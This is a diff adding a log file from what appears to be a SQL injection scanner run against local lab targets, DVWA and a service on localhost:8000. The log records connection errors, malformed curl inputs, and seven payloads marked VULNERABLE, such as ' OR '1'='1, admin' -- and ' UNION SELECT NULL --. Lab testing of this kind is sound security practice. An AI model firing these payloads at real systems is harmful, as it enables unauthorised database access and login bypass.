@@ -1,0 +1,21 @@
+[2026-06-17 14:20:22.913460] [ERROR] http://localhost/dvwa/vulnerabilities/sqli/ | HTTPConnectionPool(host='localhost', port=80): Max retries exceeded with url: /dvwa/vulnerabilities/sqli/?id=%27+OR+%271%27%3D%271 (Caused by NewConnectionError("HTTPConnection(host='localhost', port=80): Failed to establish a new connection: [Errno 61] Connection refused"))
+[2026-06-17 14:20:22.913561] [ERROR] http://localhost/dvwa/vulnerabilities/sqli/ | HTTPConnectionPool(host='localhost', port=80): Max retries exceeded with url: /dvwa/vulnerabilities/sqli/?id=%27 (Caused by NewConnectionError("HTTPConnection(host='localhost', port=80): Failed to establish a new connection: [Errno 61] Connection refused"))
+[2026-06-17 14:20:22.913699] [ERROR] http://localhost/dvwa/vulnerabilities/sqli/ | HTTPConnectionPool(host='localhost', port=80): Max retries exceeded with url: /dvwa/vulnerabilities/sqli/?id=%22+OR+%221%22%3D%221 (Caused by NewConnectionError("HTTPConnection(host='localhost', port=80): Failed to establish a new connection: [Errno 61] Connection refused"))
+[2026-06-17 14:20:22.913724] [ERROR] http://localhost/dvwa/vulnerabilities/sqli/ | HTTPConnectionPool(host='localhost', port=80): Max retries exceeded with url: /dvwa/vulnerabilities/sqli/?id=%27%27 (Caused by NewConnectionError("HTTPConnection(host='localhost', port=80): Failed to establish a new connection: [Errno 61] Connection refused"))
+[2026-06-17 14:20:22.913774] [ERROR] http://localhost/dvwa/vulnerabilities/sqli/ | HTTPConnectionPool(host='localhost', port=80): Max retries exceeded with url: /dvwa/vulnerabilities/sqli/?id=admin%27+-- (Caused by NewConnectionError("HTTPConnection(host='localhost', port=80): Failed to establish a new connection: [Errno 61] Connection refused"))
+[2026-06-17 14:20:23.921021] [ERROR] http://localhost/dvwa/vulnerabilities/sqli/ | HTTPConnectionPool(host='localhost', port=80): Max retries exceeded with url: /dvwa/vulnerabilities/sqli/?id=%27+OR+1%3D1+-- (Caused by NewConnectionError("HTTPConnection(host='localhost', port=80): Failed to establish a new connection: [Errno 61] Connection refused"))
+[2026-06-17 14:20:23.921097] [ERROR] http://localhost/dvwa/vulnerabilities/sqli/ | HTTPConnectionPool(host='localhost', port=80): Max retries exceeded with url: /dvwa/vulnerabilities/sqli/?id=%27+UNION+SELECT+NULL+-- (Caused by NewConnectionError("HTTPConnection(host='localhost', port=80): Failed to establish a new connection: [Errno 61] Connection refused"))
+[2026-06-17 14:26:58.890695] [ERROR] curl http://localhost:8000 | No connection adapters were found for 'curl http://localhost:8000'
+[2026-06-17 14:26:58.890829] [ERROR] curl http://localhost:8000 | No connection adapters were found for 'curl http://localhost:8000'
+[2026-06-17 14:26:58.890955] [ERROR] curl http://localhost:8000 | No connection adapters were found for 'curl http://localhost:8000'
+[2026-06-17 14:26:58.891012] [ERROR] curl http://localhost:8000 | No connection adapters were found for 'curl http://localhost:8000'
+[2026-06-17 14:26:58.891096] [ERROR] curl http://localhost:8000 | No connection adapters were found for 'curl http://localhost:8000'
+[2026-06-17 14:26:59.897836] [ERROR] curl http://localhost:8000 | No connection adapters were found for 'curl http://localhost:8000'
+[2026-06-17 14:26:59.898020] [ERROR] curl http://localhost:8000 | No connection adapters were found for 'curl http://localhost:8000'
+[2026-06-17 14:27:55.982052] [VULNERABLE] http://localhost:8000 | Payload: '
+[2026-06-17 14:27:55.985627] [VULNERABLE] http://localhost:8000 | Payload: ''
+[2026-06-17 14:27:55.987881] [VULNERABLE] http://localhost:8000 | Payload: admin' --
+[2026-06-17 14:27:55.991204] [VULNERABLE] http://localhost:8000 | Payload: ' UNION SELECT NULL --
+[2026-06-17 14:27:55.991763] [VULNERABLE] http://localhost:8000 | Payload: " OR "1"="1
+[2026-06-17 14:27:55.992233] [VULNERABLE] http://localhost:8000 | Payload: ' OR '1'='1
+[2026-06-17 14:27:55.996129] [VULNERABLE] http://localhost:8000 | Payload: ' OR 1=1 --
